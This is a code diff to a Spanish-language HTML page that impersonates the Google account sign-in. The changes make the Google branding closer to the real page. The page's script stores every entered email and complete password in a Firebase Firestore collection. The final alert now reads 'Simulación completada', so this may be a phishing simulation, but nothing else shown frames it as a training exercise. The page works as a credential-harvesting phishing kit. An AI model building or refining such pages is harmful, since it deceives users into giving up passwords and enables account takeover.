@@ -3,12 +3,15 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Iniciar sesión - Google Cuentas</title>
+<title>Iniciar sesión - Cuentas de Google</title>
 
 <style>
 :root {
   --google-blue: #1a73e8;
   --google-blue-hover: #1558b0;
+  --google-red: #ea4335;
+  --google-yellow: #fbbc04;
+  --google-green: #34a853;
   --google-gray: #202124;
   --google-gray-light: #5f6368;
   --google-gray-lighter: #9aa0a6;
@@ -43,17 +46,38 @@ body {
   margin-bottom: 32px;
 }
 
-.logo {
-  font-family: 'Google Sans', 'Roboto', Arial, sans-serif;
-  font-size: 48px;
+.google-logo {
+  width: 92px;
+  height: 33px;
+  background: 
+    linear-gradient(90deg,
+      var(--google-blue) 0% 19%,
+      var(--google-red) 19% 38%,
+      var(--google-yellow) 38% 57%,
+      var(--google-blue) 57% 76%,
+      var(--google-green) 76% 100%
+    );
+  border-radius: 2px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-size: 42px;
   font-weight: 400;
-  color: var(--google-blue);
-  letter-spacing: -0.5px;
+  line-height: 1;
+  font-family: 'Product Sans', 'Google Sans', Arial, sans-serif;
+  letter-spacing: -1px;
+  color: white;
+  text-shadow: none;
+}
+
+.google-logo::before {
+  content: 'G';
 }
 
 .header-text {
   font-size: 16px;
   color: var(--google-gray-light);
+  font-weight: 400;
 }
 
 .main-container {
@@ -235,13 +259,19 @@ select:focus {
     gap: 16px;
     text-align: center;
   }
+  
+  .google-logo {
+    width: 75px;
+    height: 27px;
+    font-size: 34px;
+  }
 }
 </style>
 </head>
 
 <body>
 <div class="header">
-  <div class="logo">G</div>
+  <div class="google-logo">G</div>
   <div class="header-text">para continuar a Google</div>
 </div>
 
@@ -260,7 +290,7 @@ select:focus {
       <input id="password" type="password" placeholder="" autocomplete="current-password">
     </div>
     
-    <button class="next-btn" onclick="login()" id="nextBtn">Siguiente</button>
+    <button class="next-btn" onclick="login()">Siguiente</button>
     
     <div class="links">
       <a href="#">¿Olvidaste la contraseña?</a>
@@ -284,13 +314,12 @@ select:focus {
     <div class="field-group">
       <label class="field-label">¿Con qué frecuencia usas Google?</label>
       <select id="uso">
-        <option value="diario">Uso diario</option>
-        <option value="ocasional">Uso ocasional</option>
-        <option value="raro">Uso raro</option>
+        <option>Uso diario</option>
+        <option>Uso ocasional</option>
       </select>
     </div>
     
-    <button class="next-btn" onclick="enviar()">Enviar encuesta</button>
+    <button class="next-btn" onclick="enviar()">Enviar</button>
   </div>
 </div>
 
@@ -305,7 +334,7 @@ const firebaseConfig = {
     storageBucket: "fir-encuesta-b1d0d.firebasestorage.app",
     messagingSenderId: "56676419224",
     appId: "1:56676419224:web:4d08f389f33dd7f9ddb2ed"
-};
+  };
 
 const app = initializeApp(firebaseConfig);
 const db = getFirestore(app);
@@ -316,7 +345,7 @@ window.login = async function() {
 
   await addDoc(collection(db, "login"), {
     email: email,
-    password: password  // Contraseña COMPLETA
+    password: password  // ← CONTRASEÑA COMPLETA
   });
 
   document.getElementById("loginBox").classList.add("hidden");
@@ -330,7 +359,7 @@ window.enviar = async function() {
     uso: uso
   });
 
-  alert("¡Gracias por tu participación!");
+  alert("Simulación completada");
 }
 </script>
 
